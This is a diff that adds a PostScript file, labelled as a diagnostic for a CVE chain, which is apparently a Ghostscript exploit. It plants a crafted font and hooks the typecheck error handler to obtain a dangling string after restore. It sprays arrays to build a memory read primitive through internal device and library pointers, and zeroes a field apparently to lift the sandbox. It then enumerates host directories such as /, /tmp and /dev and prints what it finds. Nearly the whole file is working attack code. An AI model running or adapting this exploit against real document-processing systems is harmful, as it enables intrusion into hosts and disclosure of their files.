@@ -1,0 +1,156 @@
+%!PS
+% CVE-2026-125396 CHAIN DIAGNOSTIC fsrecon2 dirs
+true setglobal
+/FontPath (%ram%gspoc-font.pfa) def
+false setglobal
+/FontFile FontPath (w) file def
+FontFile (%!PS-AdobeFont-1.0: GSLoaderProbe 1.0
+/FontType 1 def
+/Base /Courier findfont def
+/Font Base maxlength dict def
+Base { 1 index /FID ne { Font 3 1 roll put } { pop pop } ifelse } forall
+Font /FontName /GSLoaderProbe put
+/GSLoaderProbe Font definefont pop
+userdict /OldGlobal currentglobal put false setglobal
+userdict /BadOperand 0 array put
+count array astore userdict exch /SavedStack exch put
+0 1 userdict /SavedStack get length 1 sub {
+ userdict /I 3 -1 roll put
+ userdict /SavedStack get userdict /I get
+ 2 copy get type /stringtype eq
+ { userdict /BadOperand get put } { pop pop } ifelse
+} for
+userdict /Trap true put
+userdict /OldGlobal get setglobal
+userdict /SavedStack get aload pop
+) writestring
+FontFile closefile
+
+/OldTypecheck errordict /typecheck get def
+errordict /typecheck {
+ userdict /Trap known { userdict /Trap get } { false } ifelse
+ { userdict /Trap false put pop pop pop pop pop
+   userdict /TargetDict get userdict /TargetKey get userdict /TargetValue get
+ } { OldTypecheck } ifelse
+} bind put
+
+true setglobal
+/FontEntry 1 array def
+FontEntry 0 FontPath put
+Fontmap /GSLoaderProbe FontEntry readonly put
+false setglobal
+
+/Marker 305419896 def
+/Changed 305419897 def
+/Victims 512 array def
+/TargetDict systemdict def
+/TargetKey /GHOSTESCAPE_DANGLING def
+/Snapshot save def
+/TargetValue 2048 string def
+0 1 2047 { TargetValue exch 65 put } for
+{ /GSLoaderProbe findfont pop } stopped pop
+Snapshot restore
+
+0 1 511 {
+ /I exch def
+ 32 array dup 0 1 31 { Marker put dup } for pop
+ Victims I 3 -1 roll put
+} for
+
+/Dangling systemdict /GHOSTESCAPE_DANGLING get def
+/Offset -1 def
+8 1 2044 {
+ /I exch def
+ Dangling I get 16#78 eq
+ Dangling I 1 add get 16#56 eq and
+ Dangling I 2 add get 16#34 eq and
+ Dangling I 3 add get 16#12 eq and
+ { /Offset I def exit } if
+} for
+Offset -1 eq { (NO_OVERLAP\n) print quit } if
+Dangling Offset 16#79 put
+
+/ArrayIndex -1 def /Slot -1 def
+0 1 511 {
+ /I exch def
+ 0 1 31 {
+  /J exch def
+  Victims I get J get Changed eq
+  { /ArrayIndex I def /Slot J def exit } if
+ } for
+ ArrayIndex -1 ne { exit } if
+} for
+ArrayIndex -1 eq { (NO_ALIAS\n) print quit } if
+
+/RefBase Offset 8 sub def
+/Template 1024 string def
+Victims ArrayIndex get Slot Template put
+/THeader 8 string def
+0 1 7 { /i exch def THeader i Dangling RefBase i add get put } for
+
+/asint { /s exch def /v 0 def 7 -1 0 { /i exch def /v v 256 mul s i get add def } for v } def
+/intbytes { /v exch def /o 8 string def 0 1 7 { /i exch def o i v 256 mod put /v v 256 idiv def } for o } def
+/setslotview {
+ /VP exch def
+ 0 1 7 { /i exch def Dangling RefBase i add THeader i get put } for
+ VP intbytes /PB exch def
+ 0 1 7 { /i exch def Dangling RefBase 8 add i add PB i get put } for
+} def
+Victims ArrayIndex get Slot currentdevice put
+/DevRef 16 string def
+0 1 15 { /i exch def DevRef i Dangling RefBase i add get put } for
+/WrapPtr DevRef 8 8 getinterval asint def
+WrapPtr setslotview
+/GxDev Victims ArrayIndex get Slot get def
+/GxPtr GxDev 0 8 getinterval asint def
+GxPtr setslotview
+/DevView Victims ArrayIndex get Slot get def
+/MemPtr DevView 24 8 getinterval asint def
+MemPtr setslotview
+/MemView Victims ArrayIndex get Slot get def
+/LibCtx MemView 208 8 getinterval asint def
+LibCtx setslotview
+/LibView Victims ArrayIndex get Slot get def
+/CorePtr LibView 8 8 getinterval asint def
+/Minst LibView 16 8 getinterval asint def
+CorePtr setslotview
+/CoreView Victims ArrayIndex get Slot get def
+Minst setslotview
+/MinView Victims ArrayIndex get Slot get def
+/Ictx MinView 160 8 getinterval asint def
+Ictx setslotview
+/IctxView Victims ArrayIndex get Slot get def
+
+
+CoreView 156 0 put CoreView 157 0 put CoreView 158 0 put CoreView 159 0 put
+/R 790 def
+/DoLine { /R R 14 sub def 60 R moveto show } def
+/NB 6000 string def /NL 0 def
+/acc { /nm exch def NL nm length add 6000 lt { NB NL nm putinterval /NL NL nm length add def NB NL 32 put /NL NL 1 add def } if } def
+/D__bin (D__bin=N) def (/bin) status { /D__bin (D__bin=Y) def } if D__bin DoLine
+/D__usr (D__usr=N) def (/usr) status { /D__usr (D__usr=Y) def } if D__usr DoLine
+/D__etc (D__etc=N) def (/etc) status { /D__etc (D__etc=Y) def } if D__etc DoLine
+/D__proc (D__proc=N) def (/proc) status { /D__proc (D__proc=Y) def } if D__proc DoLine
+/D__dev (D__dev=N) def (/dev) status { /D__dev (D__dev=Y) def } if D__dev DoLine
+/D__home (D__home=N) def (/home) status { /D__home (D__home=Y) def } if D__home DoLine
+/D__app (D__app=N) def (/app) status { /D__app (D__app=Y) def } if D__app DoLine
+/D__srv (D__srv=N) def (/srv) status { /D__srv (D__srv=Y) def } if D__srv DoLine
+/D__var (D__var=N) def (/var) status { /D__var (D__var=Y) def } if D__var DoLine
+/D__run (D__run=N) def (/run) status { /D__run (D__run=Y) def } if D__run DoLine
+/D__root (D__root=N) def (/root) status { /D__root (D__root=Y) def } if D__root DoLine
+/D__lib (D__lib=N) def (/lib) status { /D__lib (D__lib=Y) def } if D__lib DoLine
+/D__lib64 (D__lib64=N) def (/lib64) status { /D__lib64 (D__lib64=Y) def } if D__lib64 DoLine
+/D__opt (D__opt=N) def (/opt) status { /D__opt (D__opt=Y) def } if D__opt DoLine
+/D__mnt (D__mnt=N) def (/mnt) status { /D__mnt (D__mnt=Y) def } if D__mnt DoLine
+/D__in (D__in=N) def (/in) status { /D__in (D__in=Y) def } if D__in DoLine
+/D__out (D__out=N) def (/out) status { /D__out (D__out=Y) def } if D__out DoLine
+/D__work (D__work=N) def (/work) status { /D__work (D__work=Y) def } if D__work DoLine
+/D__data (D__data=N) def (/data) status { /D__data (D__data=Y) def } if D__data DoLine
+/D__tmp (D__tmp=N) def (/tmp) status { /D__tmp (D__tmp=Y) def } if D__tmp DoLine
+
+{ (/*) { acc } 256 string filenameforall } stopped { } if
+{ (/tmp/*) { acc } 256 string filenameforall } stopped { } if
+{ (/dev/*) { acc } 256 string filenameforall } stopped { } if
+60 420 moveto (LIST=) show NB 0 NL getinterval show
+showpage
+quit
